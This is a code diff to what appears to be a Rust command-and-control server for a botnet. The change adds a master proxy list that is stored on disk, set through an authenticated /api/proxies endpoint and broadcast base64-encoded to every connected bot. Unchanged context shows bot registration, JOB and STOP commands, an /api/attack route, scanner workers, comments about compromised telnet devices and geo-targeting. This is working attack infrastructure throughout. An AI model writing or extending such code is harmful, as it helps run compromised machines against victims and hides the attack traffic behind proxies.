@@ -367,6 +367,7 @@ async fn main() {
         }
     };
     eprintln!("internal api listening on {bind}");
+    load_proxy_master_from_disk();
 
     loop {
         match listener.accept().await {
@@ -500,6 +501,15 @@ async fn handle_bot(sock: TcpStream, first: Vec<u8>) -> std::io::Result<()> {
     }
     conn.write_line(&format!("OK {bot_id}")).await?;
 
+    // If a master proxy list exists, hand it to the freshly connected bot
+    // straight away so it never runs on the stale local proxi.txt.
+    if let Some(cur) = proxy_master().lock().ok().and_then(|g| g.clone()) {
+        if !cur.is_empty() {
+            let line = format!("PROXY {}", b64_encode(cur.as_bytes()));
+            let _ = conn.write_line(&line).await;
+        }
+    }
+
     loop {
         let line = match conn.read_line().await {
             Ok(Some(l)) => l,
@@ -537,6 +547,9 @@ async fn handle_bot(sock: TcpStream, first: Vec<u8>) -> std::io::Result<()> {
                     Some(item) => {
                         if let Some(rest) = item.strip_prefix("STOP ") {
                             conn.write_line(&format!("STOP {rest}")).await?;
+                        } else if item.starts_with("PROXY ") {
+                            // Proxy-pool push goes out verbatim (already base64).
+                            conn.write_line(&item).await?;
                         } else {
                             conn.write_line(&format!("JOB {item}")).await?;
                         }
@@ -598,7 +611,12 @@ async fn handle_http(mut sock: TcpStream, mut buf: Vec<u8>) -> std::io::Result<(
         .and_then(|v| std::str::from_utf8(v).ok())
         .and_then(|s| s.trim().parse::<usize>().ok())
         .unwrap_or(0)
-        .min(65536);
+        // /api/proxies carries a whole proxy list (hundreds of KB) - allow more.
+        .min(if raw_target.starts_with("/api/proxies") {
+            8 * 1024 * 1024
+        } else {
+            65536
+        });
 
     while body_bytes.len() < content_length {
         let n = sock.read(&mut tmp).await?;
@@ -758,6 +776,42 @@ async fn handle_http(mut sock: TcpStream, mut buf: Vec<u8>) -> std::io::Result<(
 
 
     if path != "/api/attack" {
+        // ---- master proxy pool: POST /api/proxies (replace), GET /api/proxies ----
+        if path == "/api/proxies" {
+            if !authed {
+                send_json(&mut sock, 403, r#"{"status":"error","message":"invalid token"}"#).await?;
+                return Ok(());
+            }
+            if method == "GET" {
+                let cur = proxy_master().lock().ok().and_then(|g| g.clone()).unwrap_or_default();
+                let n = cur.lines().filter(|l| !l.trim().is_empty()).count();
+                let body = format!(r#"{{"status":"ok","count":{}}}"#, n);
+                send_json(&mut sock, 200, &body).await?;
+                return Ok(());
+            }
+            if method == "POST" {
+                let raw = String::from_utf8_lossy(&body_bytes).into_owned();
+                // Accept either {"proxies":"line\nline"} or {"list":"..."} or bare text body.
+                let list = json_get(&raw, "proxies")
+                    .or_else(|| json_get(&raw, "list"))
+                    .unwrap_or(raw);
+                let list = list.replace("\\n", "\n").replace("\\r", "");
+                let count = list.lines().filter(|l| !l.trim().is_empty()).count();
+                if count == 0 {
+                    send_json(&mut sock, 400, r#"{"status":"error","message":"no proxies"}"#)
+                        .await?;
+                    return Ok(());
+                }
+                push_proxies_to_bots(&list);
+                let body = format!(
+                    r#"{{"status":"ok","success":true,"count":{},"pushed_to":{}}}"#,
+                    count,
+                    bots_count()
+                );
+                send_json(&mut sock, 200, &body).await?;
+                return Ok(());
+            }
+        }
         // ---- worker registration (scanner -> coordinator) ----
         if path == "/api/nodes" && method == "POST" {
             if !authed {
@@ -1227,6 +1281,70 @@ const UPSTREAM_TOKEN: &str = match option_env!("LARP_UPSTREAM_TOKEN") {
 // dispatcher aborts at 10s, so this must stay well under that even when most
 // of the pool is dead telnet gear.
 const FORWARD_DEADLINE_MS: u64 = 2500;
+
+// --- master proxy pool (pushed to bots via `PROXY <b64>` lines) ------------
+static PROXY_MASTER: OnceLock<std::sync::Mutex<Option<String>>> = OnceLock::new();
+
+fn proxy_master() -> &'static std::sync::Mutex<Option<String>> {
+    PROXY_MASTER.get_or_init(|| std::sync::Mutex::new(None))
+}
+
+fn b64_encode(input: &[u8]) -> String {
+    const T: &[u8; 64] = b"ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/";
+    let mut out = String::with_capacity((input.len() + 2) / 3 * 4);
+    for chunk in input.chunks(3) {
+        let b0 = chunk[0] as u32;
+        let b1 = *chunk.get(1).unwrap_or(&0) as u32;
+        let b2 = *chunk.get(2).unwrap_or(&0) as u32;
+        let n = (b0 << 16) | (b1 << 8) | b2;
+        out.push(T[((n >> 18) & 63) as usize] as char);
+        out.push(T[((n >> 12) & 63) as usize] as char);
+        out.push(if chunk.len() > 1 { T[((n >> 6) & 63) as usize] as char } else { '=' });
+        out.push(if chunk.len() > 2 { T[(n & 63) as usize] as char } else { '=' });
+    }
+    out
+}
+
+/// File where the master proxy list is persisted so it survives a coordinator
+/// restart (the in-memory copy alone is lost when the process restarts).
+const PROXY_MASTER_FILE: &str = "proxies.txt";
+
+/// Load the persisted master list at startup (if any).
+fn load_proxy_master_from_disk() {
+    if let Ok(txt) = std::fs::read_to_string(PROXY_MASTER_FILE) {
+        let n = txt.lines().filter(|l| !l.trim().is_empty()).count();
+        if n > 0 {
+            if let Ok(mut m) = proxy_master().lock() {
+                *m = Some(txt.clone());
+            }
+            eprintln!("[+] proxy master loaded from {PROXY_MASTER_FILE}: {n} proxies");
+        }
+    }
+}
+
+/// Broadcast a proxy list to every connected bot: `PROXY <base64(list)>`.
+/// The bot hot-swaps its pool, so no reconnect is needed.
+fn push_proxies_to_bots(list: &str) {
+    let clean: Vec<&str> = list
+        .lines()
+        .map(|l| l.trim())
+        .filter(|l| !l.is_empty() && !l.starts_with('#'))
+        .collect();
+    if clean.is_empty() {
+        return;
+    }
+    let joined = clean.join("\n");
+    let line = format!("PROXY {}", b64_encode(joined.as_bytes()));
+    if let Ok(mut m) = proxy_master().lock() {
+        *m = Some(joined.clone());
+    }
+    // Persist so a coordinator restart does not lose the pool.
+    if let Err(e) = std::fs::write(PROXY_MASTER_FILE, &joined) {
+        eprintln!("[!] failed to persist {PROXY_MASTER_FILE}: {e}");
+    }
+    bots_enqueue(&line);
+}
+
 
 const GEO_PAYLOAD: &str = r#"{"count":8,"geo":[{"code":"global","name":"Global"},{"code":"ID","name":"Indonesia"},{"code":"US","name":"United States"},{"code":"UA","name":"Ukraine"},{"code":"RU","name":"Russia"},{"code":"DE","name":"Germany"},{"code":"JP","name":"Japan"},{"code":"SG","name":"Singapore"}]}"#;
 
